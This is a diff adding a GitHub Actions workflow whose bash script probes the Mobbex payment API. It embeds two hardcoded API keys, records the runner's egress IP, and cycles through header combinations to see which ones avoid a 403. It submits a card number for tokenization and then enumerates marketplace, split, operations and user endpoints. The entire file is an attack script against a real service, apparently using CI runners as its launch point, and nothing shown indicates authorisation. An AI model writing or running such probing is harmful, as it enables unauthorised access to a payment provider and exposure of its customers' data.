@@ -1,0 +1,64 @@
+name: split2
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          DK="LtCrJ16P4C1ZObKWOnwB26vAvn9ijkET71MF2KdL"
+          SK="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
+
+          # combo: label method url mode body   mode= X (x-api-key only) | A (api-key only) | B (both) | N (none)
+          c() { # label m url mode body
+            local lab="$1" m="$2" url="$3" mode="$4" bod="$5"
+            local hs=()
+            case "$mode" in
+              X) hs=(-H "x-api-key: $SK") ;;
+              A) hs=(-H "api-key: $SK") ;;
+              B) hs=(-H "api-key: $SK" -H "x-api-key: $SK") ;;
+              N) hs=() ;;
+            esac
+            local full code srv body
+            if [ "$m" = "GET" ]; then
+              full=$(curl -s -i -m 20 -A "a" -H 'x-mobbex-env: desktop.app' "${hs[@]}" "$url")
+            else
+              full=$(curl -s -i -m 20 -A "a" -H 'x-mobbex-env: desktop.app' "${hs[@]}" -H 'content-type: application/json' -X "$m" "$url" -d "$bod")
+            fi
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 220 | tr '\n' ' ' | tr -s ' ')
+            echo "[$lab|$mode] $m $url -> ${code} ${srv:-APP} | $body"
+          }
+
+          SPLIT_T='{"total":100,"currency":"ARS","reference":"sp1","description":"d","split":[{"tax_id":"30121231235","total":100,"reference":"p1","fee":0,"entity":"1","hold":false}],"customer":{"email":"d@d.com","identification":"23234234","name":"D"}}'
+          CHK='{"total":100,"currency":"ARS","reference":"r1","description":"d","customer":{"email":"d@d.com","identification":"23234234","name":"D"},"options":{"domain":"x.com"},"wallet":true}'
+
+          echo "########## 1. header combo baseline on GET /p/entity ##########"
+          for m in X A B N; do c "entity" GET "https://api.mobbex.com/p/entity" "$m" ""; sleep 1; done
+          echo "########## 2. header combo baseline on GET /p/accounts/1/info ##########"
+          for m in X A B N; do c "acc1" GET "https://api.mobbex.com/p/accounts/1/info" "$m" ""; sleep 1; done
+          echo "########## 3. header combo on POST /p/sources/token (tokenize) ##########"
+          SRC='{"source":{"card":{"number":"4507990000000010","month":"12","year":"34","identification":"12123123","name":"Cliente Demo"}}}'
+          for m in X A B N; do c "token" POST "https://api.mobbex.com/p/sources/token" "$m" "$SRC"; sleep 1; done
+          echo "########## 4. header combo on POST /p/checkout (split) ##########"
+          for m in X A B N; do c "chk" POST "https://api.mobbex.com/p/checkout" "$m" "$CHK"; sleep 1; done
+
+          echo "########## 5. with WORKING recipe, enumerate split/marketplace endpoints ##########"
+          # try each mode; whichever returns non-403 we keep enumerating with
+          for m in X B A; do
+            echo "----- MODE=$m -----"
+            c "$m/marketplace" GET "https://api.mobbex.com/p/marketplace" "$m" ""
+            c "$m/split"       GET "https://api.mobbex.com/p/split" "$m" ""
+            c "$m/chk_split"   POST "https://api.mobbex.com/p/checkout" "$m" "$SPLIT_T"
+            c "$m/payorder"    GET "https://api.mobbex.com/p/payment_order" "$m" ""
+            c "$m/operations"  GET "https://api.mobbex.com/p/operations?page=1&limit=5" "$m" ""
+            c "$m/user"        GET "https://api.mobbex.com/p/user" "$m" ""
+            sleep 1
+          done
+          true
